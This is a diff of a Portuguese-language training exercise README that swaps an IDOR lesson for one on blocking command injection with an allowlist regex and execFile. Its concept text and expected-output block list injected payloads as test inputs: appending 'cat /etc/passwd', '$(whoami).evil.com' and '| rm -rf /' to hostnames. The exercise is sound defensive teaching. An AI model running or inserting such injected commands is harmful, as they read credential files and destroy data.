@@ -1,21 +1,25 @@
-# Exercício 14 — Corrigindo IDOR (Broken Object Level Authorization)
+# Exercício 14 — Defesa contra Command Injection
 
 ## 🎯 Objetivo
-Impedir que um usuário acesse pedidos de outro usuário apenas trocando o ID na URL.
+Validar argumentos antes de passá-los para utilitários de sistema (ex: `ping`), bloqueando metacaracteres de shell (`;`, `|`, `&&`, `$()`).
 
 ## 📖 Conceito (Aprenda antes de codar)
-**IDOR (OWASP API1)** é a vulnerabilidade #1 em APIs modernas: o sistema checa se você está *logado*, mas esquece de checar se o recurso solicitado **pertence a você** (ou se você é `admin`).
+**Command Injection** ocorre quando concatenamos input do usuário em `exec("ping -c 1 " + host)`.
+Se o atacante envia `8.8.8.8; cat /etc/passwd`, o shell executa o segundo comando!
+Defesa: **allowlist estrita** (ex: apenas letras, números, ponto e hífen para hostnames) + `execFile` sem shell.
 
 ## 📝 O que fazer
 Abra o arquivo `exercicio14.js` e complete os `// TODO:`:
-1. Corrija `obterPedido(usuario, pedidoId)` retornando `403 FORBIDDEN` se `pedido.ownerId !== usuario.id && usuario.role !== 'admin'`.
+1. Complete `validarHostSeguro(host)` aceitando apenas strings que casem com `/^[a-zA-Z0-9.-]+$/` (sem espaços, `;`, `|`, `&`, `$`, backticks).
 
 ## 💡 Dica
-Verifique primeiro se o pedido existe (`404 NOT_FOUND`) e depois a autorização (`403 FORBIDDEN`).
+Teste `typeof host === 'string' && /^[a-zA-Z0-9.-]+$/.test(host)`.
 
 ## ✅ Resultado esperado
 ```text
-Dono acessando proprio pedido: 200 OK
-Outro usuario tentando IDOR: 403 FORBIDDEN
-Admin acessando pedido: 200 OK
+google.com -> PERMITIDO
+8.8.8.8 -> PERMITIDO
+google.com; cat /etc/passwd -> BLOQUEADO
+$(whoami).evil.com -> BLOQUEADO
+1.1.1.1 | rm -rf / -> BLOQUEADO
 ```
